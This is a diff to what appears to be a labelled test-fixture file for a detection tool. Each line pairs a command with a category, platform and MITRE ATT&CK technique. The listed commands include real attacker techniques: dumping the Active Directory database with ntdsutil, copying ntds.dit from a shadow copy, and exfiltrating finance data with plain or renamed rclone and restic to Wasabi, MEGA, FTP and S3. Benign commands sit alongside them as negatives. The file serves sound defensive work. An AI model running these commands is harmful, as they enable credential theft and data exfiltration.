@@ -73,9 +73,17 @@ Veeam-Get-Creds.ps1	credential	windows	Veeam-Get-Creds	T1555
 ntdsutil "ac i ntds" "ifm" "create full c:\temp\ifm" q q	credential	windows	AD database through ntdsutil IFM	T1003.003
 cmd /c copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\ntds.dit C:\ProgramData\n.dit	credential	windows	ntds.dit copied from a shadow copy (INC)	T1003.003
 ntdsutil.exe /?	none	windows	ntdsutil help	
-rclone.exe copy "Z:\Finance" wasabi:bucket --max-age 2y --exclude "AppData/**"	exfil	windows	rclone to Wasabi (The Gentlemen)	T1567.002
-sihosts.exe copy "E:" ftp:data --transfers 45	exfil	windows	renamed rclone (Lunar Spider)	T1567.002
-winupdate.exe backup --files-from C:\Users\Public\Documents\new.txt	exfil	windows	renamed restic (INC)	T1567.002
-winupdate.exe init -r s3:s3.wasabisys.com/bucket	exfil	windows	renamed restic repository on S3	T1567.002
+rclone.exe copy "Z:\Finance" wasabi:bucket --max-age 2y --exclude "AppData/**"	exfil	both	rclone to Wasabi (The Gentlemen)	T1567.002
+sihosts.exe copy "E:" ftp:data --transfers 45	exfil	both	renamed rclone (Lunar Spider)	T1567.002
+winupdate.exe backup --files-from C:\Users\Public\Documents\new.txt	exfil	both	renamed restic (INC)	T1567.002
+winupdate.exe init -r s3:s3.wasabisys.com/bucket	exfil	both	renamed restic repository on S3	T1567.002
 rclone version	none	windows	rclone without a copy	
 robocopy C:\src D:\dst /MIR	none	windows	an ordinary local copy	
+rclone copy /srv/finance mega:dump --transfers 16	exfil	both	rclone to MEGA from a Linux server	T1567.002
+./.cache/sysd sync /home/ wasabi:bk --transfers 32 --no-check-certificate	exfil	both	renamed rclone on Linux	T1567.002
+restic -r s3:s3.amazonaws.com/bucket init	exfil	both	restic repository on S3, -r first	T1567.002
+restic backup --files-from /tmp/list.txt	exfil	both	restic backup of a file list
+rclone version	none	both	rclone asked for its version copies nothing
+rsync -av /srv/ backup:/srv/	none	both	rsync is not rclone
+git init	none	both	a git repository is not a backup repository
+cp -r backup /mnt/usb	none	both	the word backup alone is not a restic run
